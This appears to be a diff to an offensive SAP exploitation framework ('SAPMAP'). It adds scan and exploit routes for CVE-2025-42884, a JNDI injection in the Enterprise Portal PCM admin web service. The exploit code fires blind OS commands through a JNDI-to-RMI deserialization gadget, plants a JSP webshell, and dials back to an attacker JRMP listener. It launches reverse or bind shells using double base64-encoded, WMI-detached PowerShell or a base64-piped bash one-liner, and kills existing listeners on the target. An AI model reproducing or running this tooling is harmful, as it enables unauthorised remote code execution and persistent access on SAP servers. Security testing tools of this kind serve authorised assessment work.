@@ -10520,6 +10520,41 @@ def create_app(api: SAPMAPApi) -> Bottle:
         _bg(f"{sid}:check_cve_31324", "Check CVE-2025-31324", _run)
         return json.dumps({"status": "started"})
 
+    @app.route("/api/node/<sid>/check_cve_2025_42884", method="POST")
+    def node_check_cve_2025_42884(sid):
+        """Non-destructive probe for CVE-2025-42884 (EP PCM admin WS unauth JNDI
+        injection).  Runs the WSDL check + JNDI timing oracle — sends only benign
+        SOAP calls and loopback latency probes, no serialized object.  Java /
+        double-stack only.
+        """
+        response.content_type = "application/json"
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        sys_type = (node.system_type or "").upper()
+        if "JAVA" not in sys_type:
+            return json.dumps({"error": "Not a Java / double-stack system — "
+                                         "CVE-2025-42884 does not apply"})
+
+        def _run():
+            print(f"[*] {sid}: Checking CVE-2025-42884 "
+                  f"(EP PCM admin WS JNDI injection)...")
+            found = sapmap_scanner.check_cve_2025_42884(node)
+            if found:
+                print(f"[!!] {sid}: VULNERABLE — PCM admin WS on port "
+                      f"{node.cve_2025_42884_port} consumes the attacker JNDI env "
+                      f"(unauth, unpatched for Note 3660969). The injection reaches "
+                      f"new InitialContext(env) → RMI deserialization sink. Next: "
+                      f"run the standalone/CLI --rce against an authorised listener.")
+            elif node.cve_2025_42884_verdict:
+                print(f"[*] {sid}: not live ({node.cve_2025_42884_verdict} · "
+                      f"{node.cve_2025_42884_evidence})")
+            else:
+                print(f"[*] {sid}: no AS Java HTTP port exposed the PCM admin WS")
+
+        _bg(f"{sid}:check_cve_42884", "Check CVE-2025-42884", _run)
+        return json.dumps({"status": "started"})
+
     @app.route("/api/node/<sid>/check_cve_2026_58240", method="POST")
     def node_check_cve_2026_58240(sid):
         """Probe MS internal port for the ASCS_GW opcode family
@@ -11278,6 +11313,61 @@ def create_app(api: SAPMAPApi) -> Bottle:
         else:
             wrapped = f"/bin/sh -c {cmd!r}"
         result = sapmap_exploit.execute_cve_2025_31324_via_shell(node, wrapped)
+        return json.dumps(result)
+
+    @app.route("/api/node/<sid>/exploit_cve_2025_42884", method="POST")
+    def node_exploit_cve_2025_42884(sid):
+        """Exploit CVE-2025-42884 (EP PCM JNDI → RMI).
+
+        mode: "command" (default) | "dropshell".
+          "command":   fire one OS command via the blind JNDI→RMI SAPojoChain
+                       gadget (runs as <sid>adm).  No stdout over the channel
+                       UNLESS a JSP webshell is already dropped — then the
+                       command routes through it for captured output.
+          "dropshell": one blind fire writes a tiny JSP webshell into irj/root
+                       and verifies it over HTTP; afterwards the OS Console /
+                       File Browser / Create-User paths get captured output.
+
+        Optional body: command, listener_host, listener_port.  listener_* is
+        the attacker JRMP endpoint the target dials back to (must be reachable
+        FROM the target); defaults to the node's 10KBLAZE attacker-IP override
+        or an auto-detected local source IP, port 1099.  Synchronous.
+        """
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        if not getattr(node, "cve_2025_42884_vulnerable", False):
+            return json.dumps({"error": "CVE-2025-42884 not confirmed on this "
+                                         "node — run Check first"})
+
+        listener_host = (data.get("listener_host") or "").strip()
+        try:
+            listener_port = int(data.get("listener_port") or 1099)
+        except (TypeError, ValueError):
+            listener_port = 1099
+
+        mode = data.get("mode", "command")
+        if mode == "dropshell":
+            result = sapmap_exploit.drop_cve_2025_42884_shell(
+                node, listener_host=listener_host, listener_port=listener_port)
+            if result.get("success"):
+                print(f"[+] {sid}: CVE-2025-42884 webshell dropped at "
+                      f"{result['shell_url']}")
+            else:
+                print(f"[-] {sid}: 42884 dropshell failed: "
+                      f"{result.get('error', '?')}")
+            return json.dumps(result)
+
+        # mode == "command"
+        cmd = (data.get("command") or "").strip()
+        if not cmd:
+            return json.dumps({"error": "command is required"})
+        # Prefer captured output via a dropped webshell; otherwise this is a
+        # blind Runtime.exec fire (success = gadget delivered, output = []).
+        result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+            node, cmd, listener_host=listener_host, listener_port=listener_port)
         return json.dumps(result)
 
     @app.route("/api/node/<sid>/betrusted_chain", method="POST")
@@ -16106,7 +16196,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         if not node:
             return json.dumps({"error": f"Node {sid} not found"})
 
-        method = data.get("method", "gateway")  # "gateway" | "sxpg" | "cve_31324"
+        method = data.get("method", "gateway")  # gateway|sxpg|cve_31324|cve_42884|…
         cmdline = data.get("cmdline", "").strip()
         command = data.get("command", "").strip()
         params = data.get("params", "").strip()
@@ -16116,7 +16206,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         # Windows vs Linux and wraps in cmd.exe /c or /bin/sh -c internally.
         # Server-side wrapping would double-wrap (e.g. "/bin/sh -c whoami"
         # passed to cmd.exe /c on Windows → path not found).  Skip it.
-        if cmdline and method == "cve_31324":
+        if cmdline and method in ("cve_31324", "cve_42884"):
             command = cmdline
             params = ""
         elif cmdline:
@@ -16215,6 +16305,32 @@ def create_app(api: SAPMAPApi) -> Bottle:
             # otherwise fall back to the blind Runtime.exec gadget.
             full = (command + (" " + params if params else "")).strip()
             result = sapmap_exploit.execute_cve_2025_31324_via_shell(node, full)
+        elif method == "cve_42884":
+            if not getattr(node, "cve_2025_42884_vulnerable", False):
+                return json.dumps({"error": "CVE-2025-42884 not confirmed — "
+                                             "run Check first"})
+            # Route through a JSP webshell dropped via 42884 (captures stdout);
+            # the first command auto-drops one.  Falls back to the blind
+            # JNDI→RMI Runtime.exec gadget (no output) if the drop fails
+            # (e.g. a Linux target).
+            full = cmdline if cmdline else (
+                command + (" " + params if params else "")).strip()
+            listener_host = (data.get("listener_host") or "").strip()
+            try:
+                listener_port = int(data.get("listener_port") or 1099)
+            except (TypeError, ValueError):
+                listener_port = 1099
+            result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                node, full, listener_host=listener_host,
+                listener_port=listener_port)
+            # Blind fire returns no output — make that legible in the console.
+            if (result.get("success") and not result.get("output")
+                    and result.get("gadget_sent")):
+                result = dict(result)
+                result["output"] = [
+                    "(command fired via CVE-2025-42884 JNDI→RMI gadget as "
+                    "<sid>adm — blind: no stdout over this channel; drop a "
+                    "webshell for captured output)"]
         elif method == "winlpe_system":
             # Elevate to NT AUTHORITY\\SYSTEM via the Windows-LPE picker
             # (EfsPotato preferred, GodPotato fallback, MiniPlasma as a
@@ -16828,6 +16944,60 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     _set_progress("Executing payload (single-shot)...")
                     result = sapmap_exploit.execute_cve_2025_31324_via_shell(
                         node, full_cmd, timeout=45.0)
+            elif method == "cve_42884":
+                # CVE-2025-42884 (EP PCM JNDI → RMI).  A JSP webshell dropped
+                # by one blind fire carries the full PowerShell / shell
+                # payload with no length limit; the blind JNDI→RMI gadget is
+                # the no-webshell / Linux fallback (execute_cve_2025_42884
+                # _via_shell auto-wraps the command Runtime.exec-safe there).
+                # Both the JRMP return listener the target dials back to and
+                # the reverse-shell listener live on local_ip.
+                raw_ps = payload.get("raw_ps_script")
+                if raw_ps:
+                    if shell_mode == "bind":
+                        _set_progress(
+                            "Clearing any old listener on target port...")
+                        kill_cmd = (
+                            f'cmd.exe /C for /f "tokens=5" %P in '
+                            f'(\'netstat -ano ^| findstr :{shell_port} '
+                            f'^| findstr LISTENING\') do '
+                            f'taskkill /F /PID %P >nul 2>&1'
+                        )
+                        try:
+                            sapmap_exploit.execute_cve_2025_42884_via_shell(
+                                node, kill_cmd, listener_host=local_ip,
+                                timeout=30.0)
+                        except Exception:
+                            pass   # best-effort cleanup
+
+                    _set_progress("Executing payload (single-shot)...")
+                    # Same WMI-detached wrapper the cve_31324 path uses: the
+                    # spawned reverse/bind PowerShell inherits no handles from
+                    # the JSP shell's cmd.exe, so no stdio leaks back.
+                    import base64 as _b64
+                    inner_enc = _b64.b64encode(
+                        raw_ps.encode("utf-16-le")).decode("ascii")
+                    wrapper_ps = (
+                        f'[void]([wmiclass]"Win32_Process").Create('
+                        f'"powershell.exe -NoProfile '
+                        f'-EncodedCommand {inner_enc}")'
+                    )
+                    outer_enc = _b64.b64encode(
+                        wrapper_ps.encode("utf-16-le")).decode("ascii")
+                    full_cmd = (f"powershell.exe -NoProfile "
+                                f"-EncodedCommand {outer_enc}")
+                    result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                        node, full_cmd, listener_host=local_ip, timeout=45.0)
+                else:
+                    # Non-Windows payload (Linux python3 one-liner) — the blind
+                    # gadget wraps it as `bash -c {echo,<b64>}|{base64,-d}|bash`.
+                    full_cmd = (payload["command"] + " " +
+                                payload["params"]).strip()
+                    if shell_mode == "bind":
+                        full_cmd = f"nohup {full_cmd} >/dev/null 2>&1 &"
+                    _set_progress("Executing payload (single-shot)...")
+                    result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                        node, full_cmd, listener_host=local_ip, timeout=45.0)
             elif method == "winlpe_system":
                 # Spawn the shell payload as NT AUTHORITY\\SYSTEM via the
                 # Windows-LPE picker.  Reuses the same WMI-detached
@@ -20785,6 +20955,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
           scan_gw:          bool  (default true)
           scan_10kblaze:    bool  (default false — slow MS-betrusted chain)
           scan_cve_31324:   bool  (default true)
+          scan_cve_42884:   bool  (default true — Java EP PCM JNDI inj.)
           scan_recon:       bool  (default true)
           include_icmad_detection:       bool (default true)
           include_router_info_detection: bool (default true)
@@ -20803,6 +20974,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
             scan_gw=bool(data.get("scan_gw", True)),
             scan_10kblaze=bool(data.get("scan_10kblaze", False)),
             scan_cve_31324=bool(data.get("scan_cve_31324", True)),
+            scan_cve_42884=bool(data.get("scan_cve_42884", True)),
             scan_recon=bool(data.get("scan_recon", True)),
             include_icmad_detection=bool(
                 data.get("include_icmad_detection", True)),
@@ -21396,6 +21568,33 @@ def create_app(api: SAPMAPApi) -> Bottle:
         _bg("_check_all_cve_31324", "Check All CVE-2025-31324", _run)
         return json.dumps({"status": "started", "systems": len(nodes)})
 
+    @app.route("/api/actions/check_all_cve_42884", method="POST")
+    def actions_check_all_cve_42884():
+        """Probe every Java / double-stack node for CVE-2025-42884.
+
+        Pure-ABAP nodes are skipped (the PCM admin WS lives on the Java
+        stack / Enterprise Portal), so the loop only hits candidates where
+        the check is meaningful.  Non-destructive (WSDL + timing oracle).
+        """
+        response.content_type = "application/json"
+        nodes = [n for n in api.state.nodes.values()
+                 if "JAVA" in (n.system_type or "").upper()]
+        if not nodes:
+            return json.dumps({"error": "No Java / double-stack systems on "
+                                         "the map"})
+
+        def _run():
+            for node in nodes:
+                print(f"[*] {node.sid}: check_cve_2025_42884 "
+                      f"({node.ip})")
+                try:
+                    sapmap_scanner.check_cve_2025_42884(node)
+                except Exception as e:
+                    print(f"[-] {node.sid}: check_cve_42884 failed: {e}")
+
+        _bg("_check_all_cve_42884", "Check All CVE-2025-42884", _run)
+        return json.dumps({"status": "started", "systems": len(nodes)})
+
     @app.route("/api/actions/check_all_cve_6287", method="POST")
     def actions_check_all_cve_6287():
         """Probe every Java / double-stack node for CVE-2020-6287 (RECON).
@@ -21788,6 +21987,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
           - gw            — every node
           - ms            — every node (39NN probe)
           - cve_31324     — Java / double-stack only
+          - cve_42884     — Java / double-stack only (EP PCM JNDI inj.)
           - cve_6287      — Java / double-stack only
           - cve_22536     — every HTTP-serving stack (ABAP/Java/WD)
           - router_info   — SAProuter nodes only
@@ -21799,7 +21999,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         response.content_type = "application/json"
         data = request.json or {}
         selected = data.get("checks") or {
-            "gw": True, "ms": True, "cve_31324": True,
+            "gw": True, "ms": True, "cve_31324": True, "cve_42884": True,
             "cve_6287": True, "cve_22536": True,
             # CVE-2026-58240 (MS ASCS_GW rogue registration) is a passive
             # pre-auth check like the other CVEs — include it in the no-body
@@ -21870,6 +22070,17 @@ def create_app(api: SAPMAPApi) -> Bottle:
                         sapmap_scanner.check_cve_2025_31324(node)
                     except Exception as e:
                         print(f"[-] {node.sid}: check_cve_31324 failed: {e}")
+                    if sapmap_stop.is_stop_requested():
+                        print(f"[!] STOP — vuln sweep aborted")
+                        return
+
+                # 3b. CVE-2025-42884 — Java / double-stack only (EP PCM JNDI)
+                if selected.get("cve_42884") and is_java:
+                    try:
+                        print(f"[*] {node.sid}: check_cve_2025_42884")
+                        sapmap_scanner.check_cve_2025_42884(node)
+                    except Exception as e:
+                        print(f"[-] {node.sid}: check_cve_42884 failed: {e}")
                     if sapmap_stop.is_stop_requested():
                         print(f"[!] STOP — vuln sweep aborted")
                         return
